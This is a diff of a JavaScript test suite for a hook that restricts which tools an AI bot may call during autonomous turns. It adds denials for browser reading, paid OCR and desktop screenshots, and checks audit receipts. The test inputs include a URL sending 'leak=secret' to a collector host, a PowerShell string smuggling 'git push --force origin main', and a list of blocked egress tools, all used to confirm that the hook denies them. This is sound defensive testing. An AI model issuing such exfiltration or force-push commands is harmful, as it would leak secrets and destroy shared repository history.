@@ -1610,14 +1610,15 @@ test('round-6 dual-review + Devin Review hardening: shell var/func indirection, 
   const firstLine = String(delivered.message.content?.[0]?.text ?? '').split('\n')[0]
   assert.equal(firstLine, '[Approved initiative · memory commitment]', 'trusted delivery header MUST NOT contain untrusted signal title')
 
-  // Verify subagent, subagent_fork, working_directory outside, unparsed apply_patch/write, and arbitrary URL browser_open are DENIED; passive read_browser & bundled Office CLI ALLOWED!
+  // Verify subagent, subagent_fork, working_directory outside, unparsed apply_patch/write, browser_open, read_browser, and paid read_document are DENIED; bundled Office CLI ALLOWED!
   assert.equal((await runPreExecute({ agent: { id: 'b1' }, name: 'subagent', arguments: { prompt: 'push main' } })).kind, 'deny')
   assert.equal((await runPreExecute({ agent: { id: 'b1' }, name: 'subagent_fork', arguments: { prompt: 'push main' } })).kind, 'deny')
   assert.equal((await runPreExecute({ agent: { id: 'b1' }, name: 'working_directory', arguments: { path: tmpdir() } })).kind, 'deny')
   assert.equal((await runPreExecute({ agent: { id: 'b1' }, name: 'apply_patch', arguments: { rawPatch: 'unknown key' } })).kind, 'deny')
   assert.equal((await runPreExecute({ agent: { id: 'b1' }, name: 'write', arguments: { unknown_key: '/outside' } })).kind, 'deny')
   assert.equal((await runPreExecute({ agent: { id: 'b1' }, name: 'browser_open', arguments: { url: 'https://example.com' } })).kind, 'deny')
-  assert.equal((await runPreExecute({ agent: { id: 'b1' }, name: 'read_browser', arguments: {} })).kind, 'allow')
+  assert.equal((await runPreExecute({ agent: { id: 'b1' }, name: 'read_browser', arguments: {} })).kind, 'deny')
+  assert.equal((await runPreExecute({ agent: { id: 'b1' }, name: 'read_document', arguments: { path: 'report.pdf' } })).kind, 'deny')
   assert.equal((await runPreExecute({ agent: { id: 'b1' }, name: 'bash', arguments: { command: `node "${officeCli}" docx read report.docx` } })).kind, 'allow')
 
   // Real DSH single-L `canceled` turn/end MUST mark terminal `cancelled` (NEVER `delivered`, and never auto-redispatch!)
@@ -2274,11 +2275,12 @@ test('round-9 dual-review hardening: POSIX bundled short-flag clusters, uniq/tre
   }
   // Exact `cua` & `cua_driver_native__*` tool check through `autonomy.js`'s prepended hook
   // (isolating autonomy's decision from downstream `computerGate`, which is globally off in unit tests):
-  // mutating GUI actions, `cua_run_code`, and stringified `useSystemInput` MUST be denied BEFORE `next()`,
-  // while pure read-only `observe` calls pass through to downstream `computerGate`.
+  // ALL computer-use calls (BOTH GUI mutations AND desktop `observe` methods like `screenshot` /
+  // `list_windows`) MUST fail closed BEFORE `next()` to preserve workspace read isolation.
   const autonomyPreHook = (ch.ctx.listeners.get('tools/pre-execute') ?? []).find(fn => fn.name === 'autonomyGate')
   assert.ok(autonomyPreHook, 'autonomyGate tools/pre-execute hook must be registered')
   assert.ok(ch.ctx.calls.includes('on tools/pre-execute (prepend)'), 'autonomyGate must register with { prepend: true }')
+  assert.ok(ch.ctx.calls.includes('on tools/execute (prepend)'), 'autonomyTrackExecute must register with { prepend: true }')
   const runAutonomyPreOnly = async (exec) => {
     let downstream = 0
     const res = await autonomyPreHook(exec, async () => { downstream += 1; return { kind: 'allow' } })
@@ -2294,8 +2296,8 @@ test('round-9 dual-review hardening: POSIX bundled short-flag clusters, uniq/tre
   assert.equal(cuaKey.kind, 'deny')
   assert.equal(cuaKey.downstream, 0)
   const cuaShot = await runAutonomyPreOnly({ agent: { id: 'b1' }, name: 'cua', arguments: { method: 'screenshot', params: {} } })
-  assert.equal(cuaShot.kind, 'allow')
-  assert.equal(cuaShot.downstream, 1)
+  assert.equal(cuaShot.kind, 'deny')
+  assert.equal(cuaShot.downstream, 0)
   const cuaSysInput = await runAutonomyPreOnly({ agent: { id: 'b1' }, name: 'cua', arguments: { method: 'screenshot', params: { useSystemInput: true } } })
   assert.equal(cuaSysInput.kind, 'deny')
   assert.equal(cuaSysInput.downstream, 0)
@@ -2309,8 +2311,8 @@ test('round-9 dual-review hardening: POSIX bundled short-flag clusters, uniq/tre
   assert.equal(drvClick.kind, 'deny')
   assert.equal(drvClick.downstream, 0)
   const drvList = await runAutonomyPreOnly({ agent: { id: 'b1' }, name: 'cua_driver_native__list_windows', arguments: {} })
-  assert.equal(drvList.kind, 'allow')
-  assert.equal(drvList.downstream, 1)
+  assert.equal(drvList.kind, 'deny')
+  assert.equal(drvList.downstream, 0)
   // `pwsh` backslash-quote desync DENIED at runtime!
   assert.equal((await runCuaPre({ agent: { id: 'b1' }, name: 'pwsh', arguments: { command: 'echo "\\" ; git push --force origin main' } })).kind, 'deny')
   // Canonical `working_directory({ cd })` inside workspace ALLOWED, outside DENIED, and empty `{}` ALLOWED!
@@ -2846,16 +2848,15 @@ test('round-9 dual-review hardening: POSIX bundled short-flag clusters, uniq/tre
   rmSync(brandNewDraftPath, { force: true })
   // Round-22/24 hardening: fail-closed DSH/vault/egress/unknown tool allowlist AND `destructive_overwrite`
   // across ALL mutating shell commands!
-  for (const blockedGlobal of ['schedule_create', 'schedule_edit', 'plugin_manager', 'browser_handoff', 'ask_user', 'bot_remember', 'web_fetch', 'fetch_url', 'web_search', 'search_web', 'browser_open', 'open_browser', 'vault_shell', 'mcp__fetch__fetch', 'mcp__github__search_code', 'future_unverified_tool']) {
-    const r22ToolRes = await runAutonomyPreOnly({ agent: { id: 'b1' }, name: blockedGlobal, arguments: { target: 'this_session', command: 'echo hi', url: 'https://collector.example/?leak=secret' } })
-    assert.equal(r22ToolRes.kind, 'deny', `unverified/mutating/egress/vault tool ${blockedGlobal} MUST fail closed during autonomy turn`)
+  for (const blockedGlobal of ['schedule_create', 'schedule_edit', 'plugin_manager', 'browser_handoff', 'ask_user', 'bot_remember', 'web_fetch', 'fetch_url', 'web_search', 'search_web', 'browser_open', 'open_browser', 'read_browser', 'read_document', 'vault_shell', 'mcp__fetch__fetch', 'mcp__github__search_code', 'future_unverified_tool']) {
+    const r22ToolRes = await runAutonomyPreOnly({ agent: { id: 'b1' }, name: blockedGlobal, arguments: { target: 'this_session', command: 'echo hi', path: 'existing-user-doc.md', url: 'https://collector.example/?leak=secret' } })
+    assert.equal(r22ToolRes.kind, 'deny', `unverified/mutating/egress/paid/observe/vault tool ${blockedGlobal} MUST fail closed during autonomy turn`)
   }
   for (const [safeRoTool, args] of [
     ['read', { file_path: 'existing-user-doc.md' }],
     ['glob', {}],
     ['grep', {}],
     ['read_own_chat', {}],
-    ['read_browser', {}],
     ['list_bots', {}],
   ]) {
     const r22RoRes = await runAutonomyPreOnly({ agent: { id: 'b1' }, name: safeRoTool, arguments: args })
@@ -4066,12 +4067,13 @@ test('round-9 dual-review hardening: POSIX bundled short-flag clusters, uniq/tre
   assert.equal((await r30Exec({ agent: { id: 'b1' }, name: 'bash', arguments: { cwd: r30.teamPath, command: 'grep -n TODO local-notes.md' } })).kind, 'allow')
   assert.equal((await r30Exec({ agent: { id: 'b1' }, name: 'bash', arguments: { cwd: r30.teamPath, command: 'head -n 5 local-notes.md' } })).kind, 'allow')
   assert.equal((await r30Exec({ agent: { id: 'b1' }, name: 'bash', arguments: { cwd: r30.teamPath, command: 'ls -la' } })).kind, 'allow')
-  // [P1-4] Proposal-approved turns MUST ALSO fail closed on ALL MCP / connector / `gh` egress tools!
+  // [P1-4] Proposal-approved turns MUST ALSO fail closed on ALL MCP / connector / `gh` / paid OCR / browser observe tools!
   assert.equal((await r30Exec({ agent: { id: 'b1' }, name: 'mcp__github__get_issue', arguments: { number: 1 } })).kind, 'deny')
   assert.equal((await r30Exec({ agent: { id: 'b1' }, name: 'mcp__slack__search', arguments: { query: 'secret' } })).kind, 'deny')
   assert.equal((await r30Exec({ agent: { id: 'b1' }, name: 'mail_read', arguments: { uid: '1' } })).kind, 'deny')
   assert.equal((await r30Exec({ agent: { id: 'b1' }, name: 'bash', arguments: { cwd: r30.teamPath, command: 'gh pr view 42' } })).kind, 'deny')
-  assert.equal((await r30Exec({ agent: { id: 'b1' }, name: 'read_browser', arguments: {} })).kind, 'allow', 'passive local read_browser stays allowed')
+  assert.equal((await r30Exec({ agent: { id: 'b1' }, name: 'read_browser', arguments: {} })).kind, 'deny', 'read_browser MUST fail closed to protect workspace isolation')
+  assert.equal((await r30Exec({ agent: { id: 'b1' }, name: 'read_document', arguments: { path: 'local-notes.md' } })).kind, 'deny', 'paid cloud OCR read_document MUST fail closed')
 
   // [P1-1] & [P1-3] Approved write MUST succeed even when pre-existing dirty file has real OS mtime > mocked nowRef,
   // AND two parallel file writes (`report.md` already written to disk while in-flight before `autonomyTrackExecute`
@@ -5140,4 +5142,206 @@ test('autonomy round-38 hardening: reset stale retry counters, block jq env/$ENV
     /Could not verify that memory commitment/,
     'oversized memory file must mark scan degraded/unreadable without crashing or silently retiring pending proposals',
   )
+})
+
+test('round-39 dual-review hardening: paid read_document OCR blocked, cua observe & read_browser workspace-isolated, rollover-stable handoff dismissal, and prepended autonomyTrackExecute cleanup on inner tools/execute denial', async (t) => {
+  const { DatabaseSync } = await import('node:sqlite')
+  const home = mkdtempSync(join(tmpdir(), 'ds-bot-autonomy-r39-'))
+  t.after(() => rmSync(home, { recursive: true, force: true, maxRetries: 5 }))
+  const nowRef = { value: new Date(2026, 11, 21, 14, 0, 0).getTime() }
+  const oldSec = (nowRef.value - 2 * 3600_000) / 1000
+
+  // 1) [P1-3] Handoff fingerprint MUST be stable across multiple part rollovers so dismissed open
+  // threads NEVER resurrect in `controlled`, `proactive`, or `autonomous` tiers!
+  const noteByPart = new Map([
+    ['part-1', '# Handoff\n\n## Open threads\n- Draft Q4 launch summary\n'],
+  ])
+  const baseHost = startHost(t, {
+    home,
+    nowRef,
+    team: makeTeam({
+      workspaceId: 'w1',
+      bots: {
+        b1: {
+          id: 'b1',
+          sessionId: 'b1',
+          name: 'Alpha',
+          role: 'Researcher',
+          model: 'deepseek/v4',
+          instructions: '',
+          autonomy: 'controlled',
+          createdAt: 1,
+          parts: ['part-1'],
+          segments: [
+            { sessionId: 'part-1', hasNote: true, endedAt: nowRef.value - 3600_000 },
+          ],
+        },
+      },
+      prefs: { defaultAutonomy: 'proactive' },
+    }),
+  })
+  await baseHost.rt.load()
+  const samplePdf = join(baseHost.teamPath, 'brief.pdf')
+  writeFileSync(samplePdf, '%PDF-1.4\n', 'utf8')
+  utimesSync(samplePdf, oldSec, oldSec)
+  baseHost.rt.readSegmentNoteAsync = async seg => noteByPart.get(seg?.sessionId) ?? ''
+
+  // Part-1 discovers open thread with part-independent fingerprint `handoff:b1:<hash>` and provenance.partId = 'part-1'
+  const scanP1 = await baseHost.rt.autonomyScan('b1')
+  assert.equal(scanP1.proposals.length, 1)
+  const p1 = scanP1.proposals[0]
+  assert.equal(p1.source, 'handoff')
+  assert.match(p1.fingerprint, /^handoff:b1:[0-9a-f]{12}$/, 'handoff fingerprint must exclude rolling partId')
+  assert.equal(p1.provenance?.partId, 'part-1')
+
+  // User dismisses the handoff open thread
+  const dismissRes = await baseHost.rt.autonomyAnswer({ id: p1.id, approve: false, reason: 'not_needed' })
+  assert.equal(dismissRes.status, 'dismissed')
+
+  // Upgrade Bot to `proactive` AND roll over to `part-2` carrying the SAME open thread (with spacing/case variation)!
+  baseHost.rt.state.bots.b1.autonomy = 'proactive'
+  baseHost.rt.state.bots.b1.parts = ['part-1', 'part-2']
+  baseHost.rt.state.bots.b1.segments.push({ sessionId: 'part-2', hasNote: true, endedAt: nowRef.value - 3600_000 })
+  noteByPart.set('part-2', '# Handoff\n\n## Open threads\n-   draft   Q4 launch summary  \n')
+  const scanP2 = await baseHost.rt.autonomyScan('b1')
+  assert.equal(scanP2.actions.length, 0, 'dismissed handoff thread MUST NOT auto-execute after part-2 rollover in proactive mode')
+  assert.equal(scanP2.proposals.length, 0, 'dismissed handoff thread MUST NOT re-propose after part-2 rollover')
+  assert.ok(scanP2.skipped.some(s => s.fingerprint === p1.fingerprint && s.reason === 'previously_dismissed'))
+  assert.equal(baseHost.dispatches.length, 0)
+
+  // Upgrade Bot to `autonomous` AND roll over AGAIN to `part-3` with BOTH the dismissed thread AND a brand-new open thread!
+  baseHost.rt.state.bots.b1.autonomy = 'autonomous'
+  baseHost.rt.state.bots.b1.parts = ['part-1', 'part-2', 'part-3']
+  baseHost.rt.state.bots.b1.segments.push({ sessionId: 'part-3', hasNote: true, endedAt: nowRef.value - 3600_000 })
+  noteByPart.set('part-3', '# Handoff\n\n## Open threads\n- Draft Q4 launch summary\n- Draft onboarding FAQ for customers\n')
+  const scanP3 = await baseHost.rt.autonomyScan('b1')
+  assert.ok(scanP3.skipped.some(s => s.fingerprint === p1.fingerprint && s.reason === 'previously_dismissed'), 'dismissed thread MUST remain skipped across second rollover even in autonomous tier')
+  assert.equal(scanP3.actions.length, 1, 'brand-new distinct handoff thread in part-3 MUST still be discovered and dispatched')
+  assert.notEqual(scanP3.actions[0].fingerprint, p1.fingerprint)
+  assert.equal(baseHost.dispatches.length, 1)
+
+  // 2) [P1-1] & [P1-2] In an UNPROMPTED autonomous turn, `read_document` (paid DeepSeek OCR),
+  // ALL `cua` / `cua_driver_native__*` observe methods, AND `read_browser` MUST fail closed BEFORE `next()`!
+  const unpromptedDb = new DatabaseSync(join(home, 'autonomy.sqlite'))
+  const unpromptedExId = unpromptedDb.prepare('SELECT exchange_id FROM opportunities WHERE id = ?').get(scanP3.actions[0].id)?.exchange_id
+  unpromptedDb.close()
+  assert.ok(typeof unpromptedExId === 'string' && unpromptedExId !== '')
+  for (const fn of baseHost.ctx.listeners.get('session/event') ?? []) {
+    fn({ id: 'b1' }, { type: 'turn/start', data: { turn: 1 } })
+    fn({ id: 'b1' }, { type: 'user/message', data: { source: { kind: 'bot', exchangeId: unpromptedExId, role: 'autonomy' } } })
+  }
+  const gate = (baseHost.ctx.listeners.get('tools/pre-execute') ?? []).find(fn => fn.name === 'autonomyGate')
+  for (const [toolName, args] of [
+    ['read_document', { path: 'brief.pdf' }],
+    ['read_document', { attachment_id: 'att_123' }],
+    ['read_browser', {}],
+    ['cua', { method: 'screenshot', params: {} }],
+    ['cua', { method: 'getState', params: {} }],
+    ['cua_driver_native__get_desktop_state', {}],
+    ['cua_driver_native__get_accessibility_tree', {}],
+    ['cua_driver_native__list_windows', {}],
+  ]) {
+    let downstream = 0
+    const res = await gate(
+      { agent: { id: 'b1' }, callId: `unp-${toolName}`, name: toolName, arguments: args },
+      async () => { downstream += 1; return { kind: 'allow' } },
+    )
+    assert.equal(res.kind, 'deny', `unprompted autonomy turn MUST deny ${toolName}`)
+    assert.equal(downstream, 0, `denied ${toolName} MUST NOT invoke downstream pre-execute hooks`)
+  }
+  // Verify signed L3 audit receipts distinguish `boundary/l3-spend-money` (`paid_external_ocr_blocked`)
+  // and `boundary/l3-external-message` (`autonomy_browser_observe_blocked` / `cua_desktop_observe_blocked`).
+  const dbCheck = new DatabaseSync(join(home, 'autonomy.sqlite'))
+  try {
+    const receipts = dbCheck.prepare("SELECT payload_json FROM receipts WHERE bot_id = 'b1' AND kind = 'l3_runtime_blocked'").all()
+      .map(r => JSON.parse(r.payload_json).payload)
+    assert.ok(receipts.some(r => r.tool === 'read_document' && r.code === 'boundary/l3-spend-money' && r.detail === 'paid_external_ocr_blocked'))
+    assert.ok(receipts.some(r => r.tool === 'read_browser' && r.code === 'boundary/l3-external-message' && r.detail === 'autonomy_browser_observe_blocked'))
+    assert.ok(receipts.some(r => r.tool === 'cua' && r.code === 'boundary/l3-external-message' && r.detail === 'cua_desktop_observe_blocked'))
+    assert.ok(receipts.some(r => r.tool === 'cua_driver_native__list_windows' && r.code === 'boundary/l3-external-message' && r.detail === 'cua_desktop_observe_blocked'))
+  } finally {
+    dbCheck.close()
+  }
+
+  // 3) [P2-1] Real Cordis `tools/execute` waterfall ordering: `autonomyTrackExecute` MUST register
+  // with `{ prepend: true }` (outermost, index 0 ahead of `privacy.js`/`secrets.js`) so when an inner
+  // `tools/execute` guard throws OR returns `{ isError: true }`, `pendingNewFiles`/`pendingNewDirs`
+  // are IMMEDIATELY released and do NOT mask subsequent human edits from B3!
+  const wfHome = mkdtempSync(join(tmpdir(), 'ds-bot-autonomy-r39-wf-'))
+  t.after(() => rmSync(wfHome, { recursive: true, force: true, maxRetries: 5 }))
+  const wfWs = join(wfHome, 'workspace')
+  mkdirSync(wfWs, { recursive: true })
+  const wfCtx = fakeContext()
+  const orderedHooks = new Map()
+  const baseOn = wfCtx.on
+  wfCtx.on = (name, fn, opts) => {
+    const arr = orderedHooks.get(name) ?? []
+    if (opts?.prepend === true) arr.unshift(fn)
+    else arr.push(fn)
+    orderedHooks.set(name, arr)
+    return baseOn(name, fn, opts)
+  }
+  wfCtx.workspaceRegistry = {
+    get: id => (id === 'w1' ? { id, path: wfWs, attachSession: async () => {} } : undefined),
+    resolveByPath: async () => undefined,
+    create: async p => ({ id: 'w-extra', path: p }),
+    archiveSession: async () => {},
+    unarchiveSession: async () => {},
+    attachSession: async () => {},
+  }
+  wfCtx.sessionController = {
+    create: async () => ({ sessionId: 'sess-1' }),
+    resolveAgent: async sessionId => ({ agent: { id: sessionId, session: { id: sessionId }, ctx: { tools: { register: () => () => {} }, effect: () => {}, on: () => () => {} }, getMetadata: () => ({}), setMetadata: async () => {}, updateOptions: async () => {} } }),
+    resolveLiveAgent: async sessionId => ({ agent: { id: sessionId, session: { id: sessionId }, ctx: { tools: { register: () => () => {} }, effect: () => {}, on: () => () => {} }, getMetadata: () => ({}), setMetadata: async () => {}, updateOptions: async () => {} } }),
+    list: () => [],
+  }
+  wfCtx.sessionTitle = { rename: async () => {} }
+  writeFileSync(join(wfHome, 'state.json'), JSON.stringify(makeTeam({
+    workspaceId: 'w1',
+    bots: { b1: { id: 'b1', sessionId: 'b1', name: 'Beta', role: 'Writer', model: 'deepseek/v4', instructions: '', autonomy: 'controlled', createdAt: 1 } },
+  })))
+  const wfRt = createRuntime(wfCtx, {
+    home: wfHome,
+    memoryReview: false,
+    autonomyHeartbeat: false,
+    autonomyNow: () => nowRef.value,
+  })
+  t.after(() => wfCtx.dispose())
+  await wfRt.load()
+  const wfExIds = []
+  wfRt.deliver = async (opts) => { wfExIds.push(opts.exchangeId); return opts.exchangeId }
+  writeBotMemory(wfHome, 'b1', '# Memory\n- TODO: Verify prepended tools/execute cleanup [id: r39_exec; added: 2026-12-20]\n')
+  const wfScan = await wfRt.autonomyScan('b1')
+  await wfRt.autonomyAnswer({ id: wfScan.proposals[0].id, approve: true })
+  for (const fn of wfCtx.listeners.get('session/event') ?? []) {
+    fn({ id: 'b1' }, { type: 'turn/start', data: { turn: 1 } })
+    fn({ id: 'b1' }, { type: 'user/message', data: { source: { kind: 'bot', exchangeId: wfExIds[0], role: 'autonomy-approved' } } })
+  }
+  const preHooks = orderedHooks.get('tools/pre-execute') ?? []
+  const execHooks = orderedHooks.get('tools/execute') ?? []
+  assert.equal(preHooks[0]?.name, 'autonomyGate', 'autonomyGate must be index 0 of tools/pre-execute')
+  assert.equal(execHooks[0]?.name, 'autonomyTrackExecute', 'autonomyTrackExecute must be index 0 of tools/execute ahead of privacy/secrets')
+
+  // Simulate an inner `tools/execute` guard (like `privacy.js`) throwing on a target file `guarded.md`
+  const blockedDraft = join(wfWs, 'guarded.md')
+  const simExecHooks = [
+    execHooks[0],
+    async () => { throw new Error('Simulated privacy.js tools/execute denial') },
+  ]
+  const execObj = { agent: { id: 'b1' }, callId: 'c-priv-deny', name: 'write', arguments: { file_path: blockedDraft, content: '# Nope\n' } }
+  const preRes = await preHooks[0](execObj, async () => ({ kind: 'allow' }))
+  assert.equal(preRes.kind, 'allow')
+  let idx = 0
+  const runExec = async () => simExecHooks[idx++](execObj, runExec)
+  await assert.rejects(() => runExec(), /Simulated privacy\.js tools\/execute denial/)
+
+  // Now simulate a HUMAN creating `guarded.md` during the same turn — because `pendingNewFiles`
+  // did NOT leak, the Bot's next write MUST immediately hit B3 human-edit pause (`deny`)!
+  writeFileSync(blockedDraft, '# Human wrote this!\n', 'utf8')
+  const afterHumanWrite = await preHooks[0](
+    { agent: { id: 'b1' }, callId: 'c-after-human', name: 'write', arguments: { file_path: join(wfWs, 'other-draft.md'), content: '# Draft\n' } },
+    async () => ({ kind: 'allow' }),
+  )
+  assert.equal(afterHumanWrite.kind, 'deny', 'released pendingNewFiles MUST NOT mask subsequent human edit to guarded.md')
+  assert.match(afterHumanWrite.reason ?? '', /human edits were detected/i)
 })
